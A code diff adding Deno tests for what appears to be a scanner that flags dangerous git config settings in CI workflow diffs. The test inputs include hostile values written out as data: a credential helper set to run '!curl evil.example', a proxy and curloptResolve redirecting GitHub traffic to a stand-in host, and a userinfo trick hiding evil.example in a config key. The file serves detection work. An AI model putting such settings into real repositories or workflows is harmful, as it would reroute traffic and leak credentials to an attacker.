@@ -46,6 +46,7 @@ Deno.test("git config URL keys separate the variable from the host", () => {
       "git -c http.https://github.com.extraheader='header' push origin",
       "git -c credential.https://github.com.helper=/path/to/helper push origin",
       "git push origin",
+      "git -c credential.https://github.com.helper='!echo hi' push origin",
       'git -c "credential.https://github.com.helper=helper" push origin',
       "git config --global 'http.https://github.com.extraheader' header",
     ]
@@ -88,6 +89,74 @@ Deno.test("git config URL keys retain disallowed and unreadable host reasons", (
         "a host could not be read",
       );
     }
+  }
+});
+
+Deno.test("git config destination values remain fail closed", () => {
+  for (
+    const setting of [
+      "http.https://github.com.proxy=evil.example:3128",
+      "http.https://github.com.curloptResolve=github.com:443:203.0.113.9",
+      "credential.https://github.com.helper='!curl evil.example'",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: git -c ${setting} push origin`]),
+      WF,
+      2,
+      "git config destination",
+    );
+  }
+  for (
+    const variable of ["proxy", "PrOxY", "curloptResolve", "CURLOPTRESOLVE"]
+  ) {
+    for (
+      const scope of [
+        "http",
+        "http.https://github.com",
+        "http.https://github.com/",
+      ]
+    ) {
+      for (const assignment of ["=evil.example:3128", " evil.example:3128"]) {
+        expectFinding(
+          diffOf(WF, [
+            `      - run: git config ${scope}.${variable}${assignment}`,
+          ]),
+          WF,
+          2,
+          scope === "http"
+            ? "no literal host could be read"
+            : "git config destination",
+        );
+      }
+    }
+  }
+  for (const slash of ["", "/"]) {
+    for (
+      const assignment of ["='!curl evil.example'", " '!curl evil.example'"]
+    ) {
+      expectFinding(
+        diffOf(WF, [
+          `      - run: git config credential.https://github.com${slash}.helper${assignment}`,
+        ]),
+        WF,
+        2,
+        "git config destination",
+      );
+    }
+  }
+});
+
+Deno.test("git config user info equals never hides the actual host", () => {
+  for (const slash of ["", "/"]) {
+    expectFinding(
+      diffOf(WF, [
+        `      - run: git config --global http.https://github.com.a=x@evil.example${slash}.extraheader v`,
+      ]),
+      WF,
+      2,
+      "evil.example",
+    );
   }
 });
 
